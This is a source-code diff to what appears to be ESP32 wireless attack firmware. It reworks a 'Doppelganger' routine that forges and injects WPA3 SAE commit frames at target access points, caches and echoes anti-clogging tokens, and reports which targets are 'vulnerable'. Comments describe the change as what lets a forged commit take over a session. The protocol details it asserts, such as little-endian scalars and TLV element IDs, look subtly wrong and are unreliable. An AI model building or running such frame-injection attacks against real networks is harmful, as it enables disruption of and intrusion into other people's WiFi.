@@ -9079,6 +9079,7 @@ void WiFiScan::RunDoppelScan(uint8_t scan_mode, uint16_t color) {
       strncpy(tgt->essid, name.c_str(), sizeof(tgt->essid) - 1);
       tgt->essid[sizeof(tgt->essid) - 1] = '\0';
       tgt->last_tx_ms = 0;
+      tgt->last_reject = 0;
       Doppelganger::init_session(tgt->sess, now_ms);
     }
   }
@@ -9132,21 +9133,32 @@ void WiFiScan::doppelRx(const uint8_t* frame, size_t len, const uint8_t* src_add
         if (status == 0) {
           Doppelganger::apply_event(tgt->sess, Doppelganger::E_AP_COMMIT_OK, now);
         } else if (status == 76) {
-          // Anti-clogging token lives after the first 32 bytes (same layout
-          // getSAEACT assumes); cache it so the next commit answers it.
-          const size_t token_len = len - 32;
-          if (token_len > 0 && token_len <= UINT16_MAX) {
+          // Cache only the SC element VALUE (the frame carries its own group
+          // and scalar elements before it) so the next commit echoes a
+          // well-formed SC element.
+          size_t i = 32;
+          const uint8_t* sc = nullptr;
+          size_t sc_len = 0;
+          while (i + 1 < len) {
+            const uint8_t id = frame[i];
+            const uint8_t elen = frame[i + 1];
+            if (i + 2 + (size_t)elen > len) break;
+            if (id == 0x4C && elen > 0) { sc = frame + i + 2; sc_len = elen; break; }
+            i += 2 + (size_t)elen;
+          }
+          if (sc && sc_len <= UINT16_MAX) {
             if (current_act) free(current_act);
-            current_act = (uint8_t*)malloc(token_len);
+            current_act = (uint8_t*)malloc(sc_len);
             if (current_act) {
-              memcpy(current_act, frame + 32, token_len);
-              this->current_act_len = (int)token_len;
+              memcpy(current_act, sc, sc_len);
+              this->current_act_len = (int)sc_len;
               memcpy(this->doppel_act_bssid, src_addr, 6);
               this->doppel_act_valid = true;
             }
           }
           Doppelganger::apply_event(tgt->sess, Doppelganger::E_AP_COMMIT_ACT, now);
         } else {
+          tgt->last_reject = status;
           Doppelganger::apply_event(tgt->sess, Doppelganger::E_AP_COMMIT_FAIL, now);
         }
       }
@@ -9210,11 +9222,13 @@ void WiFiScan::doppelAttackLoop(uint32_t currentTime) {
                tgt->victim[0], tgt->victim[1], tgt->victim[2],
                tgt->victim[3], tgt->victim[4], tgt->victim[5]);
       char line[128];
-      snprintf(line, sizeof(line), "DOPPEL %s %s %s tx=%lu apok=%lu act=%lu fail=%lu alive_age=%lus",
+      snprintf(line, sizeof(line), "DOPPEL %s %s %s tx=%lu apok=%lu act=%lu fail=%lu reject=%u alive_age=%lus",
                tgt->essid, macs, Doppelganger::verdict_str(v),
                (unsigned long)tgt->sess.commits, (unsigned long)tgt->sess.ap_ok,
                (unsigned long)tgt->sess.ap_act, (unsigned long)tgt->sess.ap_fail,
-               tgt->sess.last_alive_ms ? (unsigned long)((currentTime - tgt->sess.last_alive_ms) / 1000) : 0);
+               (unsigned)tgt->last_reject,
+               (tgt->sess.last_alive_ms && currentTime > tgt->sess.last_alive_ms)
+                 ? (unsigned long)((currentTime - tgt->sess.last_alive_ms) / 1000) : 0);
       Serial.println(line);
     }
   }
@@ -9271,6 +9285,7 @@ void WiFiScan::doppelAttackLoop(uint32_t currentTime) {
           case Doppelganger::V_PROBING:
           case Doppelganger::V_OBSERVING: color = TFT_YELLOW; break;
           case Doppelganger::V_NO_RESPONSE: color = TFT_SILVER; break;
+          case Doppelganger::V_REJECTED: color = TFT_ORANGE; break;
           case Doppelganger::V_VULNERABLE: color = TFT_RED; break;
           case Doppelganger::V_SURVIVED: color = TFT_GREEN; break;
           case Doppelganger::V_NO_BASELINE: color = TFT_CYAN; break;
@@ -9362,6 +9377,7 @@ bool WiFiScan::sendSAECommitFrame(uint8_t* targ_addr, uint8_t* src_addr, bool in
 
   uint8_t *current_index = frame + 32;
   size_t scalar_len = 32;
+  uint8_t scalar_be[32];
 
   if (mbedtls_mpi_fill_random(&prec_int, scalar_len, mbedtls_ctr_drbg_random, &ctr_drbg) != 0)
     return false;
@@ -9372,7 +9388,7 @@ bool WiFiScan::sendSAECommitFrame(uint8_t* targ_addr, uint8_t* src_addr, bool in
       return false;
   }
 
-  if (mbedtls_mpi_write_binary(&prec_int, current_index, scalar_len) != 0) return false;
+  if (mbedtls_mpi_write_binary(&prec_int, scalar_be, scalar_len) != 0) return false;
 
   if (mbedtls_ecp_mul(&ecp_group, &ecp_point, &prec_int, &ecp_group.G, mbedtls_ctr_drbg_random, &ctr_drbg) != 0) return false;
 
@@ -9380,26 +9396,35 @@ bool WiFiScan::sendSAECommitFrame(uint8_t* targ_addr, uint8_t* src_addr, bool in
 
   if ((write_bin_result != 0) || (bin_len != 65)) return false;
 
-  for (size_t i = 0; i < scalar_len; i++)
-    current_index++;
+  // 802.11 SAE commit content: Commit Scalar element (0x3C) and Commit
+  // Circle element (0x3D); scalars and coordinates travel little-endian.
+  // wpa_supplicant-style parsers reject the previous TLV-less big-endian
+  // layout with a status != 0, so a commit could never take over a session.
+  *current_index++ = 0x3C; // Commit Scalar
+  *current_index++ = (uint8_t)scalar_len;
+  for (int i = (int)scalar_len - 1; i >= 0; i--)
+    *current_index++ = scalar_be[i];
 
-  for (size_t i = 0; i < 64; i++)
-    current_index[i] = ecp_point_bin[i + 1];
+  *current_index++ = 0x3D; // Commit Circle (uncompressed X||Y, no 0x04 prefix)
+  *current_index++ = 64;
+  for (int i = 32; i >= 1; i--) // X, little-endian
+    *current_index++ = ecp_point_bin[i];
+  for (int i = 64; i >= 33; i--) // Y, little-endian
+    *current_index++ = ecp_point_bin[i];
 
-  for (int i = 0; i < 64; i++)
-    current_index++;
+  static const uint8_t sae_groups_ie[4] = {0x36, 0x02, 0x13, 0x00}; // SAE Groups: ECC-256 only
+  memcpy(current_index, sae_groups_ie, sizeof(sae_groups_ie));
+  current_index += sizeof(sae_groups_ie);
 
-  // If ACT exists, append it to the frame
-  if (include_act && this->current_act_len > 0 && current_act != NULL) {
-    *current_index++ = 0x4C; // ACT required
+  // If an SC (anti-clogging) element value was cached, echo it back
+  if (include_act && this->current_act_len > 0 && current_act != NULL &&
+      this->current_act_len <= UINT8_MAX) {
+    *current_index++ = 0x4C; // SC element
 
-    *current_index++ = this->current_act_len;
+    *current_index++ = (uint8_t)this->current_act_len;
 
-    for (size_t i = 0; i < this->current_act_len; i++)
-      current_index[i] = current_act[i];
-
-    for (int i = 0; i < this->current_act_len; i++)
-      current_index++;
+    memcpy(current_index, current_act, (size_t)this->current_act_len);
+    current_index += this->current_act_len;
   }
 
   if (esp_wifi_80211_tx(WIFI_IF_STA, frame, current_index - frame, false) != ESP_OK)
@@ -9449,11 +9474,22 @@ bool WiFiScan::getSAEACT(const uint8_t *frame, size_t frame_len, uint16_t &group
     if (frame[28] == 0x4C &&
         wifi_scan_obj.currentScanMode != WIFI_ATTACK_COOKIE_GUZZLER) {
 
-      const uint8_t *act_index = frame + frame_header_len;
-      act_len_out = frame_len - frame_header_len;
+      const uint8_t *act_index = nullptr;
+      act_len_out = 0;
+
+      // Scan the auth-frame elements for the SC (anti-clogging) element and
+      // cache its value only, so echoes are well-formed TLVs.
+      size_t i = frame_header_len;
+      while (i + 1 < frame_len) {
+        const uint8_t id = frame[i];
+        const uint8_t elen = frame[i + 1];
+        if (i + 2 + (size_t)elen > frame_len) break;
+        if (id == 0x4C && elen > 0) { act_index = frame + i + 2; act_len_out = elen; break; }
+        i += 2 + (size_t)elen;
+      }
 
       // Copy ACT
-      if (act_len_out != 0) {
+      if (act_index && act_len_out != 0) {
         if (current_act)
           free(current_act);
 
